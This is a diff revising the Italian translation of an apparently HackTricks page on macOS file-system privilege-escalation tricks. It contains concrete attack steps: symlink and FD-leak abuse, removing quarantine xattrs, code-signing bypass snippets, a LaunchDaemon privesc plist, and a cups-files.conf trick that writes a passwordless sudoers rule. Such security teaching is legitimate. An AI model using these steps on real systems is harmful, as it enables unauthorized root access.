@@ -1,34 +1,34 @@
-# Trucchi per il filesystem di macOS
+# <span class="translation-source-anchor" id="macos-fs-tricks"></span>Trucchi del file system di macOS
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## Combinazioni di permessi POSIX
+## <span class="translation-source-anchor" id="posix-permissions-combinations"></span>Combinazioni di permessi POSIX
 
-Per una **directory**, i tre bit di permesso hanno un significato diverso da quello che hanno per un file normale. `chmod(1)` chiama il bit di esecuzione "**search**" quando viene applicato a una directory:<sup>[[2]](#references)</sup>
+Per una **directory**, i tre bit di permesso hanno un significato diverso rispetto a un file normale. `chmod(1)` chiama il bit di esecuzione «**ricerca**» quando è applicato a una directory:<sup>[[2]](#references)</sup>
 
 > `0100` Per i file, consente l'esecuzione da parte del proprietario. Per le directory, consente al proprietario di **cercare** nella directory.
 
-- **read** - puoi **enumerare** le voci della directory (elencarne i nomi).
-- **write** - puoi **creare, rinominare ed eliminare voci** nella directory. Nota che questo è una proprietà della directory *contenitore*, non del file: puoi eliminare un file che non puoi leggere o scrivere, purché tu possa scrivere nella sua directory padre.
-  - Per eliminare una **sottodirectory**, questa deve essere vuota, il che a sua volta richiede diritti sufficienti per rimuovere tutto ciò che contiene.
-  - Se la directory ha il **bit sticky** (`S_ISVTX`, come `/tmp`), l'operazione è limitata: POSIX stabilisce che un processo può rimuovere o rinominare file al suo interno solo se è proprietario del file, proprietario della directory o dispone dei privilegi appropriati.<sup>[[1]](#references)</sup>
-- **execute / search** - ti è **consentito attraversare** la directory. La risoluzione dei nomi di percorso individua ogni componente "nella directory specificata dal suo predecessore", quindi **perdere i diritti di ricerca su un singolo componente del prefisso del percorso rende tutto ciò che si trova al di sotto irraggiungibile tramite il percorso**, anche se il file finale è leggibile da tutti.<sup>[[1]](#references)</sup>
+- **lettura** - è possibile **elencare** le voci della directory (visualizzarne i nomi).
+- **scrittura** - è possibile **creare, rinominare ed eliminare voci** nella directory. Si noti che questa è una proprietà della directory *contenitrice* , non del file: è possibile eliminare un file che non si può leggere o modificare, purché si possa scrivere nella directory padre.
+  - Per eliminare una **sottodirectory** , questa deve essere vuota; ciò richiede a sua volta permessi sufficienti per rimuovere tutto ciò che contiene.
+  - Se la directory ha lo **sticky bit** (`S_ISVTX`, come `/tmp`), questa operazione è limitata: POSIX stabilisce che un processo può rimuovere o rinominare file al suo interno solo se è proprietario del file, proprietario della directory o dispone dei privilegi appropriati.<sup>[[1]](#references)</sup>
+- **esecuzione / ricerca** - è **consentito attraversare** la directory. La risoluzione dei nomi di percorso individua ciascun componente «nella directory specificata dal componente precedente», quindi **perdere i permessi di ricerca su un qualsiasi componente del prefisso del percorso rende irraggiungibile tramite percorso tutto ciò che si trova al di sotto**, anche se il file finale è leggibile da tutti.<sup>[[1]](#references)</sup>
 
-### Combinazioni pericolose
+### <span class="translation-source-anchor" id="dangerous-combinations"></span>Combinazioni pericolose
 
-**Come sovrascrivere un file/cartella di proprietà di root**, se:
+**Come sovrascrivere un file/una cartella di proprietà di root**, ma:
 
-- Il **proprietario** di una directory padre nel percorso è l'utente
-- Il **proprietario** di una directory padre nel percorso è un **gruppo di utenti** con **accesso in scrittura**
+- Il **proprietario della directory** padre lungo il percorso è l'utente
+- Il **proprietario della directory** padre lungo il percorso è un **gruppo di utenti** con **accesso in scrittura**
 - Un **gruppo** di utenti ha accesso in **scrittura** al **file**
 
-Con una qualsiasi delle combinazioni precedenti, un attacker potrebbe **iniettare** un **sym/hard link** nel percorso previsto per ottenere una scrittura arbitraria con privilegi.
+Con una qualsiasi delle combinazioni precedenti, un aggressore potrebbe **inserire** un **collegamento simbolico/rigido** nel percorso previsto per ottenere una scrittura arbitraria con privilegi elevati.
 
-### Caso speciale: cartella root R+X
+### <span class="translation-source-anchor" id="folder-root-rx-special-case"></span>Caso speciale delle cartelle root R+X
 
-Questo deriva direttamente dalla regola di risoluzione dei nomi di percorso descritta sopra. Se una **directory concede R+X solo a root**, i file al suo interno sono irraggiungibili *tramite il percorso* per chiunque altro, ma i **bit di permesso dei file stessi potrebbero comunque essere permissivi**. L'unico ostacolo è la directory.
+Questo deriva direttamente dalla regola di risoluzione dei nomi di percorso descritta sopra. Se una **directory concede R+X solo a root**, nessun altro può raggiungere i file al suo interno *tramite percorso* , ma i **bit di permesso dei file stessi potrebbero comunque essere permissivi**. L'unico ostacolo è la directory.
 
-Quindi, qualsiasi primitive che consenta di portare il file **fuori da quella directory** — ad esempio un processo privilegiato che **sposta/rinomina/copia** un percorso scelto dall'attacker in una posizione che puoi attraversare — si trasforma in una lettura arbitraria, senza mai dover aggirare i permessi del file stesso:
+Quindi, qualsiasi meccanismo che consenta di portare il file **fuori da quella directory** — ad esempio un processo privilegiato che **sposta/rinomina/copia** un percorso scelto dall'aggressore in una posizione che è possibile *attraversare* — consente una lettura arbitraria senza dover mai aggirare i permessi del file stesso:
 
 ```bash
 # Reproduce the primitive locally
@@ -42,30 +42,30 @@ cat /tmp/locked/data.txt     # Permission denied
 sudo ls -l /tmp/locked/
 ```
 
-Cerca strumenti privilegiati che spostano file (installer, rotatori di log, collector di crash/diagnostica, funzionalità di backup ed «export») e che accettano un percorso sorgente da un utente con privilegi inferiori.
+Cercate programmi privilegiati che spostano file (programmi di installazione, strumenti di rotazione dei log, raccoglitori di arresti anomali/diagnostica, funzionalità di backup ed «esportazione») e che accettano un percorso sorgente fornito da un utente con privilegi inferiori.
 
-## Symbolic Link / Hard Link
+## <span class="translation-source-anchor" id="symbolic-link--hard-link"></span>Collegamento simbolico / collegamento rigido
 
-### File/cartella permissivi
+### <span class="translation-source-anchor" id="permissive-filefolder"></span>File/cartella con permessi permissivi
 
-Se un processo privilegiato scrive dati in un **file** che potrebbe essere **controllato** da un **utente con privilegi inferiori**, o che potrebbe essere stato **creato in precedenza** da un utente con privilegi inferiori, l'utente potrebbe semplicemente **puntarlo a un altro file** tramite un Symbolic o Hard link, e il processo privilegiato scriverà in quel file.
+Se un processo privilegiato scrive dati in un **file** che potrebbe essere **controllato** da un **utente con privilegi inferiori** o che potrebbe essere stato **creato in precedenza** da un utente con privilegi inferiori. L’utente potrebbe semplicemente **indirizzarlo a un altro file** tramite un collegamento simbolico o fisico, e il processo con privilegi scriverà su quel file.
 
-Controlla le altre sezioni per verificare dove un attacker potrebbe **abusare di una scrittura arbitraria per elevare i privilegi**.
+Controlla le altre sezioni per individuare i casi in cui un utente malintenzionato potrebbe **sfruttare una scrittura arbitraria per aumentare i privilegi**.
 
-### Open `O_NOFOLLOW`
+### <span class="translation-source-anchor" id="open-o_nofollow"></span>Apri `O_NOFOLLOW`
 
-Secondo [`open(2)`](https://keith.github.io/xcode-man-pages/open.2.html): *"Se `O_NOFOLLOW` viene usato nella maschera e il file di destinazione passato a `open()` è un symbolic link, `open()` fallirà."* Viene controllato solo il **componente finale**: ogni **componente intermedio** viene comunque risolto e seguito. Quindi, uno sviluppatore che ha «protetto» una scrittura con `O_NOFOLLOW` può comunque essere attaccato piantando un symlink in una qualsiasi **directory padre** del percorso di destinazione.<sup>[[3]](#references)</sup>
+Secondo [`open(2)`](https://keith.github.io/xcode-man-pages/open.2.html): *«Se nella maschera viene usato `O_NOFOLLOW` e il file di destinazione passato a `open()` è un collegamento simbolico, la chiamata a `open()` fallirà.»* Viene controllato solo il componente **finale** — ogni componente **intermedio** viene comunque risolto e seguito. Quindi, uno sviluppatore che ha «protetto» una scrittura con `O_NOFOLLOW` può comunque essere attaccato tramite un collegamento simbolico inserito in una qualsiasi **directory padre** del percorso di destinazione.<sup>[[3]](#references)</sup>
 
-La stessa man page documenta i flag che chiudono effettivamente questa falla:<sup>[[3]](#references)</sup>
+La stessa pagina man documenta i flag che risolvono davvero il problema:<sup>[[3]](#references)</sup>
 
-- **`O_NOFOLLOW_ANY`** — *"se ... qualsiasi componente del percorso passato a `open()` è un symbolic link, `open()` fallirà."*
-- **`O_RESOLVE_BENEATH`** — *"se ... la risoluzione del percorso specificato esce dalla directory associata al fd, `openat()` fallirà."*
+- **`O_NOFOLLOW_ANY`** — *«se ... un qualsiasi componente del percorso passato a `open()` è un collegamento simbolico, la chiamata a `open()` fallirà.»*
+- **`O_RESOLVE_BENEATH`** — *«se ... la risoluzione del percorso specificato esce dalla directory associata al descrittore di file, la chiamata a `openat()` fallirà.»*
 
-Altrimenti, `openat()` relativo a un FD di directory già convalidato, oppure `realpath()` seguito da una nuova convalida, sono le opzioni rimanenti per impedire la sostituzione di symlink nei componenti intermedi del percorso.
+Altrimenti, le opzioni rimanenti per impedire la sostituzione dei collegamenti simbolici lungo il percorso sono usare `openat()` relativamente a un descrittore di directory già convalidato, oppure `realpath()` e una nuova convalida.
 
 ## .fileloc
 
-I file con estensione **`.fileloc`** possono puntare ad altre applicazioni o binari, così quando vengono aperti, sarà l'applicazione/il binario a essere eseguito.\
+I file con estensione **`.fileloc`** possono rimandare ad altre applicazioni o file binari; quando vengono aperti, sarà l’applicazione o il file binario a essere eseguito.\
 Esempio:
 
 ```xml
@@ -81,20 +81,20 @@ Esempio:
 </plist>
 ```
 
-## Descrittori di file
+## <span class="translation-source-anchor" id="file-descriptors"></span>Descrittori di file
 
-### Leak FD (senza `O_CLOEXEC`)
+### <span class="translation-source-anchor" id="leak-fd-no-o_cloexec"></span>Perdita di descrittori di file (senza `O_CLOEXEC`)
 
-Se una chiamata a `open` non include il flag `O_CLOEXEC`, il descrittore di file verrà ereditato dal processo figlio. Quindi, se un processo privilegiato apre un file privilegiato ed esegue un processo controllato dall’attaccante, quest’ultimo **erediterà il FD del file privilegiato**.
+Se una chiamata a `open` non include il flag `O_CLOEXEC`, il descrittore di file viene ereditato dal processo figlio. Pertanto, se un processo con privilegi apre un file privilegiato ed esegue un processo controllato dall’utente malintenzionato, quest’ultimo **erediterà il descrittore di file del file privilegiato**.
 
-L’esempio canonico è la **LPE `DYLD_PRINT_TO_FILE` in OS X 10.10** ([SektionEins](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html)):<sup>[[4]](#references)</sup>
+L’esempio classico è la **`DYLD_PRINT_TO_FILE`** ([SektionEins](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html)):<sup>[[4]](#references)</sup>
 
-- `dyld` rispettava `DYLD_PRINT_TO_FILE=/path` anche nei **binari ristretti (suid root)**, perché quella specifica variabile veniva analizzata al di fuori di `processDyldEnvironmentVariable()`.
+- `dyld` rispettava `DYLD_PRINT_TO_FILE=/path` anche nei **binari con restrizioni (suid root)**, perché quella specifica variabile veniva analizzata al di fuori di `processDyldEnvironmentVariable()`.
 - Eseguiva `open(loggingPath, O_WRONLY | O_CREAT | O_APPEND, 0644)`, quindi **creava un file di proprietà di root in un percorso arbitrario**.
-- Il FD **non veniva mai chiuso e non aveva il flag close-on-exec**, quindi ogni processo figlio del binario suid ereditava un **FD scrivibile verso un file di proprietà di root**.
-- Eseguendo, ad esempio, `DYLD_PRINT_TO_FILE=/etc/target suid_binary` e leggendo poi nel processo figlio il numero del FD ereditato, si otteneva la possibilità di scrivere arbitrariamente su file di proprietà di root; persino `fcntl(fd, F_SETFL, 0)` cancellava `O_APPEND`, consentendo di sovrascrivere invece di aggiungere in coda.
+- Il descrittore di file **non veniva mai chiuso e non aveva il flag close-on-exec**, quindi ogni processo figlio del binario suid ereditava un **descrittore di file scrivibile relativo a un file di proprietà di root**.
+- Ad esempio, eseguendo `DYLD_PRINT_TO_FILE=/etc/target suid_binary` e leggendo poi nel processo figlio il numero del descrittore ereditato, si otteneva la possibilità di scrivere arbitrariamente su file di proprietà di root; persino `fcntl(fd, F_SETFL, 0)` cancellava `O_APPEND`, consentendo di sovrascrivere anziché aggiungere.
 
-Lo stesso schema si presenta ogni volta che un processo privilegiato apre un file **prima** di eseguire con `exec` qualcosa che controlli (strumenti helper, editor in stile `crontab` invocati tramite `$EDITOR`, file di log/debug aperti da un percorso indicato da una variabile d’ambiente...). Elenca i FD ereditati con:
+Lo stesso schema si presenta ogni volta che un processo con privilegi apre un file **prima** di eseguire con `exec` qualcosa che controlli (strumenti ausiliari, editor in stile `crontab` avviati tramite `$EDITOR`, file di log o debug aperti usando un percorso specificato da una variabile d’ambiente...). Elenca i descrittori di file ereditati con:
 
 ```bash
 # From inside the child process
@@ -103,19 +103,19 @@ ls -l /dev/fd/
 lsof -p $$
 ```
 
-Qualsiasi valore superiore a `2` che punta a un file che non puoi aprire autonomamente è una primitiva di arbitrary-write (o arbitrary-read).
+Qualsiasi descrittore sopra `2` che punta a un file che non puoi aprire autonomamente costituisce una primitiva di scrittura (o lettura) arbitraria.
 
-## Evitare i trucchi con gli xattr di quarantine
+## <span class="translation-source-anchor" id="avoid-quarantine-xattrs-tricks"></span>Evita i trucchi con gli attributi estesi di quarantena
 
-### Rimuoverlo
+### <span class="translation-source-anchor" id="remove-it"></span>Rimuovilo
 
 ```bash
 xattr -d com.apple.quarantine /path/to/file_or_app
 ```
 
-### Flag uchg / uchange / uimmutable
+### <span class="translation-source-anchor" id="uchg--uchange--uimmutable-flag"></span>Flag uchg / uchange / uimmutable
 
-Se un file o una cartella ha questo attributo immutabile, non sarà possibile impostarvi un xattr
+Se un file/una cartella ha questo attributo immutabile, non sarà possibile applicarvi un xattr
 
 ```bash
 echo asd > /tmp/asd
@@ -127,11 +127,11 @@ ls -lO /tmp/asd
 # check the "uchg" in the output
 ```
 
-### File system senza supporto xattr
+### <span class="translation-source-anchor" id="file-systems-without-xattr-support"></span>File system senza supporto per gli xattr
 
-Non tutti i file system che macOS può montare memorizzano nativamente gli **attributi estesi**. HFS+ e APFS lo fanno; **FAT32, exFAT e la maggior parte dei mount NFS non lo fanno**: macOS li emula scrivendo un file laterale **AppleDouble** chiamato `._<filename>` ([The Eclectic Light Company](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)).<sup>[[5]](#references)</sup>
+Non tutti i file system che macOS può montare memorizzano nativamente gli **attributi estesi** . HFS+ e APFS sì; **FAT32, exFAT e (la maggior parte dei) montaggi NFS no** — macOS li simula scrivendo un file laterale **AppleDouble** denominato `._<filename>` ([The Eclectic Light Company](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)).<sup>[[5]](#references)</sup>
 
-Questo è importante per la quarantena, perché l'xattr viene mantenuto solo se può essere effettivamente scritto **e riletto** dallo stesso volume:
+Questo è importante per la quarantena, perché l'xattr sopravvive solo se può essere effettivamente scritto **e riletto** dallo stesso volume:
 
 ```bash
 # Check whether a mount point round-trips xattrs at all
@@ -140,21 +140,21 @@ xattr -p com.apple.quarantine /Volumes/SOMEUSB/file
 ls -a /Volumes/SOMEUSB/          # look for the ._file AppleDouble companion
 ```
 
-Se il volume viene letto in seguito tramite un percorso che ignora il file companion `._` (o se il file companion viene rimosso/eliminato), il file arriva **senza un flag di quarantena** — e un `.app` non in quarantena è sufficiente per uscire dall’App Sandbox, come descritto in [macOS Sandbox Debug & Bypass](../macos-sandbox/macos-sandbox-debug-and-bypass/README.md#bypassing-quarantine-attribute).
+Se in seguito il volume viene letto tramite un percorso che ignora il file associato `._` (o se questo viene rimosso/eliminato), il file arriva **senza un flag di quarantena** — e un `.app` non in quarantena è sufficiente per evadere l'App Sandbox, come illustrato in [Debug e bypass della sandbox di macOS](../macos-sandbox/macos-sandbox-debug-and-bypass/README.md#bypassing-quarantine-attribute).
 
-### Comportamento di writeextattr ACL e AppleDouble quarantine
+### <span class="translation-source-anchor" id="writeextattr-acl-and-appledouble-quarantine-behavior"></span>Comportamento di quarantena di writeextattr ACL e AppleDouble
 
-Per l’esempio di ACL `writeextattr`, il meccanismo AppleDouble `com.apple.acl.text` e i passaggi per la creazione e la convalida del sidecar, consulta [riproduzione del bypass della quarantena AppleDouble/ACL](macos-appledouble-acl-quarantine-bypass.md).
+Per l'esempio ACL `writeextattr`, il meccanismo AppleDouble `com.apple.acl.text` e i passaggi per creare e convalidare il file laterale, consulta [Riproduzione del bypass della quarantena tramite AppleDouble/ACL](macos-appledouble-acl-quarantine-bypass.md).
 
-## Bypass dei controlli della firma
+## <span class="translation-source-anchor" id="bypass-signature-checks"></span>Eludere i controlli della firma
 
-### Bypass dei controlli sui platform binaries
+### <span class="translation-source-anchor" id="bypass-platform-binaries-checks"></span>Eludere i controlli dei binari della piattaforma
 
-Alcuni controlli di sicurezza verificano se il binary è un **platform binary**, ad esempio per consentire la connessione a un servizio XPC. Tuttavia, come illustrato in uno dei bypass descritti in https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/, è possibile aggirare questo controllo ottenendo un platform binary (come /bin/ls) e iniettando l’exploit tramite dyld usando la variabile d’ambiente `DYLD_INSERT_LIBRARIES`.<sup>[[7]](#references)</sup>
+Alcuni controlli di sicurezza verificano se il binario è un **binario della piattaforma**, ad esempio per consentire la connessione a un servizio XPC. Tuttavia, come illustrato in un bypass in https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/, è possibile eludere questo controllo procurandosi un binario della piattaforma (come /bin/ls) e iniettando l'exploit tramite dyld usando una variabile d'ambiente variabile `DYLD_INSERT_LIBRARIES`.<sup>[[7]](#references)</sup>
 
-### Bypass dei flag `CS_REQUIRE_LV` e `CS_FORCED_LV`
+### <span class="translation-source-anchor" id="bypass-flags-cs_require_lv-and-cs_forced_lv"></span>Eludere i flag `CS_REQUIRE_LV` e `CS_FORCED_LV`
 
-È possibile che un binary in esecuzione modifichi i propri flag per aggirare i controlli con un codice come:<sup>[[7]](#references)</sup>
+È possibile che un binario in esecuzione modifichi i propri flag per eludere i controlli, ad esempio con codice come:<sup>[[7]](#references)</sup>
 
 ```c
 // Code from https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/
@@ -171,11 +171,11 @@ NSLog(@"=====Inject successfully into %d(%@), csflags=0x%x", pid, exePath, statu
 
 
 
-## Bypass Code Signatures
+## <span class="translation-source-anchor" id="bypass-code-signatures"></span>Eludere le firme del codice
 
-I bundle contengono il file **`_CodeSignature/CodeResources`**, che contiene l'**hash** di ogni singolo **file** nel **bundle**. Nota che l'hash di CodeResources è anche **incorporato nell'eseguibile**, quindi non possiamo modificarlo nemmeno.
+I bundle contengono il file **`_CodeSignature/CodeResources`** , che include l'**hash** di ogni singolo **file** nel **bundle**. Nota che anche l'hash di CodeResources è **incorporato nell'eseguibile**, quindi non possiamo modificarlo.
 
-Tuttavia, ci sono alcuni file la cui firma non verrà controllata: questi hanno la chiave `omit` nel plist, come:
+Tuttavia, ci sono alcuni file la cui firma non viene controllata: nel plist sono contrassegnati dalla chiave omit, ad esempio:
 
 ```xml
 <dict>
@@ -221,15 +221,15 @@ Tuttavia, ci sono alcuni file la cui firma non verrà controllata: questi hanno 
 </dict>
 ```
 
-È possibile calcolare la firma di una risorsa dalla CLI con:
+È possibile calcolare la firma di una risorsa dalla riga di comando con:
 
 ```bash
 openssl dgst -binary -sha1 /System/Cryptexes/App/System/Applications/Safari.app/Contents/Resources/AppIcon.icns | openssl base64
 ```
 
-## Montare i dmg
+## <span class="translation-source-anchor" id="mount-dmgs"></span>Montare i file DMG
 
-Un utente può montare un dmg personalizzato creato anche sopra alcune cartelle esistenti. Ecco come creare un pacchetto dmg personalizzato con contenuti personalizzati:
+Un utente può montare un file DMG personalizzato, creato persino sopra alcune cartelle esistenti. Ecco come creare un pacchetto DMG personalizzato con contenuti personalizzati:
 
 ```bash
 # Create the volume
@@ -252,20 +252,20 @@ hdiutil detach /private/tmp/mnt 1>/dev/null
 hdiutil create -srcfolder justsome.app justsome.dmg
 ```
 
-Di solito macOS monta i dischi comunicando con il servizio Mach `com.apple.DiskArbitrarion.diskarbitrariond` (fornito da `/usr/libexec/diskarbitrationd`). Se si aggiunge il parametro `-d` al file plist di LaunchDaemons e si riavvia, i log verranno salvati in `/var/log/diskarbitrationd.log`.\
-Tuttavia, è possibile usare strumenti come `hdik` e `hdiutil` per comunicare direttamente con l'estensione del kernel `com.apple.driver.DiskImages`.
+Di solito macOS monta i dischi comunicando con il servizio Mach `com.apple.DiskArbitrarion.diskarbitrariond` (fornito da `/usr/libexec/diskarbitrationd`). Se si aggiunge il parametro `-d` al file plist di LaunchDaemons e lo si riavvia, i log verranno registrati in `/var/log/diskarbitrationd.log`.\
+Tuttavia, è possibile usare strumenti come `hdik` e `hdiutil` per comunicare direttamente con il kext `com.apple.driver.DiskImages`.
 
-## Scritture arbitrarie
+## <span class="translation-source-anchor" id="arbitrary-writes"></span>Scritture arbitrarie
 
-### Script sh periodici
+### <span class="translation-source-anchor" id="periodic-sh-scripts"></span>Script sh periodici
 
-Se il tuo script può essere interpretato come **script shell**, potresti sovrascrivere lo script shell **`/etc/periodic/daily/999.local`**, che verrà eseguito ogni giorno.
+Se il tuo script può essere interpretato come uno **script shell** , potresti sovrascrivere lo script shell **`/etc/periodic/daily/999.local`** , che verrà eseguito ogni giorno.
 
 Puoi **simulare** l'esecuzione di questo script con: **`sudo periodic daily`**
 
-### Daemons
+### <span class="translation-source-anchor" id="daemons"></span>Demoni
 
-Scrivi un **LaunchDaemon** arbitrario, come **`/Library/LaunchDaemons/xyz.hacktricks.privesc.plist`**, con un plist che esegua uno script arbitrario, ad esempio:
+Scrivi un **LaunchDaemon** arbitrario, come **`/Library/LaunchDaemons/xyz.hacktricks.privesc.plist`** , con un plist che esegua uno script arbitrario, ad esempio:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -286,21 +286,21 @@ Scrivi un **LaunchDaemon** arbitrario, come **`/Library/LaunchDaemons/xyz.hacktr
 
 Genera semplicemente lo script `/Applications/Scripts/privesc.sh` con i **comandi** che vuoi eseguire come root.
 
-### File Sudoers
+### <span class="translation-source-anchor" id="sudoers-file"></span>File Sudoers
 
-Se hai **arbitrary write**, puoi creare un file nella cartella **`/etc/sudoers.d/`** per concederti i privilegi **sudo**.
+Se hai la possibilità di **scrivere file arbitrariamente**, potresti creare un file nella cartella **`/etc/sudoers.d/`** per concederti i privilegi **sudo** .
 
-### File PATH
+### <span class="translation-source-anchor" id="path-files"></span>File PATH
 
-Il file **`/etc/paths`** è uno dei principali file che popola la variabile d'ambiente PATH. Per sovrascriverlo devi essere root, ma se uno script eseguito da un **processo privilegiato** esegue un **comando senza il percorso completo**, potresti riuscire a **hijackarlo** modificando questo file.
+Il file **`/etc/paths`** è uno dei principali punti in cui viene popolata la variabile d'ambiente PATH. Per sovrascriverlo devi essere root, ma se uno script eseguito da un **processo privilegiato** lancia un **comando senza specificarne il percorso completo**, potresti riuscire a **dirottarlo** modificando questo file.
 
 Puoi anche scrivere file in **`/etc/paths.d`** per aggiungere nuove cartelle alla variabile d'ambiente `PATH`.
 
 ### cups-files.conf
 
-Questa tecnica è stata usata in [questo writeup](https://www.kandji.io/blog/macos-audit-story-part1).<sup>[[8]](#references)</sup>
+Questa tecnica è stata usata in [questa analisi tecnica](https://www.kandji.io/blog/macos-audit-story-part1).<sup>[[8]](#references)</sup>
 
-Crea il file `/etc/cups/cups-files.conf` con il seguente contenuto:
+Crea il file `/etc/cups/cups-files.conf` con il contenuto seguente:
 
 ```
 ErrorLog /etc/sudoers.d/lpe
@@ -308,24 +308,24 @@ LogFilePerm 777
 <some junk>
 ```
 
-Questo creerà il file `/etc/sudoers.d/lpe` con permessi 777. Il testo extra alla fine serve a generare il log degli errori.
+In questo modo verrà creato il file `/etc/sudoers.d/lpe` con i permessi 777. Il testo superfluo alla fine serve a innescare la creazione del log degli errori.
 
-Poi, scrivi in `/etc/sudoers.d/lpe` la configurazione necessaria per elevare i privilegi, ad esempio `%staff ALL=(ALL) NOPASSWD:ALL`.
+Quindi, scrivi in `/etc/sudoers.d/lpe` la configurazione necessaria per elevare i privilegi, ad esempio `%staff ALL=(ALL) NOPASSWD:ALL`.
 
-Infine, modifica di nuovo il file `/etc/cups/cups-files.conf`, indicando `LogFilePerm 700`, in modo che il nuovo file sudoers diventi valido quando si invoca `cupsctl`.
+Quindi modifica di nuovo il file `/etc/cups/cups-files.conf` impostando `LogFilePerm 700`, affinché il nuovo file sudoers diventi valido eseguendo `cupsctl`.
 
-### Uscita dalla sandbox
+### <span class="translation-source-anchor" id="sandbox-escape"></span>Evasione dalla sandbox
 
-È possibile uscire dalla sandbox di macOS con una scrittura arbitraria sul FS. Per alcuni esempi, consulta la pagina [macOS Auto Start](../../../../macos-auto-start-locations.md), ma una tecnica comune consiste nello scrivere un file delle preferenze di Terminal in `~/Library/Preferences/com.apple.Terminal.plist` che esegue un comando all'avvio e invocarlo con `open`.
+È possibile evadere dalla sandbox di macOS tramite una scrittura arbitraria nel file system. Per alcuni esempi, consulta la pagina [Avvio automatico su macOS](../../../../macos-auto-start-locations.md), ma un metodo comune consiste nello scrivere un file di preferenze di Terminale in `~/Library/Preferences/com.apple.Terminal.plist` che esegua un comando all'avvio e richiamarlo con `open`.
 
-## Generare file scrivibili da altri utenti
+## <span class="translation-source-anchor" id="generate-writable-files-as-other-users"></span>Generare file scrivibili come altri utenti
 
-Una primitiva di privesc molto comune consiste nel **far creare un file per te a un processo con privilegi elevati** in una directory che controlli, mantenendo poi **l'accesso in scrittura** a quel file. Servono due elementi:
+Un espediente molto comune per l'escalation dei privilegi consiste nel fare in modo che un **processo privilegiato crei un file per te** in una directory che controlli, mantenendo poi **l'accesso in scrittura** a quel file. Sono necessari due elementi:
 
-1. Una directory di tua proprietà (o sulla quale puoi impostare una **ACL ereditabile**), in modo che qualsiasi elemento creato al suo interno erediti i tuoi permessi.
-2. Un processo privilegiato/`suid` a cui si possa indicare **dove** creare un file, tipicamente tramite una variabile d'ambiente di debug/logging, un file di configurazione o l'API XPC di un helper.
+1. Una directory di tua proprietà (o in cui puoi impostare un'**ACL ereditabile**), così che qualsiasi elemento creato al suo interno erediti i tuoi permessi.
+2. Un processo privilegiato/`suid` a cui si possa indicare **dove** creare un file, in genere tramite una variabile d'ambiente di debug/log, un file di configurazione o l'API XPC di un helper.
 
-La parte relativa all'**ACL ereditabile** è ciò che ti consente di scrivere nel file creato anche se è di proprietà di un altro utente. I flag di ereditarietà `file_inherit` / `directory_inherit` sono documentati in [`chmod(1)`](https://keith.github.io/xcode-man-pages/chmod.1.html):<sup>[[2]](#references)</sup>
+La parte dell'**ACL ereditabile** è ciò che rende il file creato scrivibile da te, anche se è di proprietà di un altro utente. I flag di ereditarietà `file_inherit` / `directory_inherit` sono documentati in [`chmod(1)`](https://keith.github.io/xcode-man-pages/chmod.1.html):<sup>[[2]](#references)</sup>
 
 ```bash
 DIRNAME=/tmp/inherit_test
@@ -337,13 +337,13 @@ chmod +a "$(whoami) allow read,write,append,execute,readattr,writeattr,readextat
 ls -lde "$DIRNAME"   # confirm the ACE is present
 ```
 
-Ora qualsiasi file creato da un processo privilegiato all'interno di `$DIRNAME` è **scrivibile da te**. Se quella directory è anche una posizione da cui in seguito viene eseguito qualcosa **come root** (`/etc/periodic/*`, `/etc/cron.d`, `/etc/sudoers.d`, una directory LaunchDaemon...), questo consente una scalata diretta dei privilegi a root. Consulta le sezioni [Sudoers File](#sudoers-file) e [cups-files.conf](#cups-filesconf) qui sopra per sapere cosa scrivere una volta ottenuto il file.
+Ora qualsiasi file creato da un processo privilegiato all'interno di `$DIRNAME` è **scrivibile da te**. Se quella directory è anche un percorso da cui in seguito viene **eseguito qualcosa come root** (`/etc/periodic/*`, `/etc/cron.d`, `/etc/sudoers.d`, una directory LaunchDaemon...), questo comporta un'escalation diretta a root. Consulta le sezioni [File sudoers](#sudoers-file) e [cups-files.conf](#cups-filesconf) qui sopra per sapere cosa scrivere una volta ottenuto il file.
 
-Per un esempio completo della catena «una variabile d'ambiente induce un processo root a creare un file e l'FD viene esposto a te», consulta [Leak FD (no `O_CLOEXEC`)](#leak-fd-no-o_cloexec) qui sopra.
+Per un esempio completo della catena «una variabile d'ambiente fa creare un file a un processo root e l'FD trapela fino a te», consulta la sezione [FD trapelato (senza `O_CLOEXEC`)](#leak-fd-no-o_cloexec) qui sopra.
 
-## Memoria condivisa POSIX
+## <span class="translation-source-anchor" id="posix-shared-memory"></span>Memoria condivisa POSIX
 
-La **memoria condivisa POSIX** consente ai processi nei sistemi operativi conformi a POSIX di accedere a un'area di memoria comune, favorendo una comunicazione più rapida rispetto ad altri metodi di comunicazione tra processi. Consiste nel creare o aprire un oggetto di memoria condivisa con `shm_open()`, impostarne la dimensione con `ftruncate()` e mapparlo nello spazio degli indirizzi del processo tramite `mmap()`. I processi possono quindi leggere e scrivere direttamente in quest'area di memoria. Per gestire l'accesso concorrente e prevenire la corruzione dei dati, si usano spesso meccanismi di sincronizzazione come mutex o semafori. Infine, i processi smappano e chiudono la memoria condivisa con `munmap()` e `close()` e, facoltativamente, rimuovono l'oggetto di memoria con `shm_unlink()`. Questo sistema è particolarmente efficace per una comunicazione IPC rapida ed efficiente negli ambienti in cui più processi devono accedere rapidamente a dati condivisi.
+La **memoria condivisa POSIX** consente ai processi nei sistemi operativi conformi a POSIX di accedere a un'area di memoria comune, facilitando comunicazioni più rapide rispetto ad altri metodi di comunicazione tra processi. Consiste nel creare o aprire un oggetto di memoria condivisa con `shm_open()`, impostarne le dimensioni con `ftruncate()` e mapparlo nello spazio degli indirizzi del processo usando `mmap()`. I processi possono quindi leggere e scrivere direttamente in quest'area di memoria. Per gestire gli accessi concorrenti e prevenire il danneggiamento dei dati, spesso si usano meccanismi di sincronizzazione come mutex o semafori. Infine, i processi rimuovono la mappatura e chiudono la memoria condivisa con `munmap()` e `close()`, e facoltativamente rimuovono l'oggetto di memoria con `shm_unlink()`. Questo sistema è particolarmente efficace per una IPC rapida ed efficiente negli ambienti in cui più processi devono accedere velocemente ai dati condivisi.
 
 <details>
 
@@ -397,7 +397,7 @@ int main() {
 
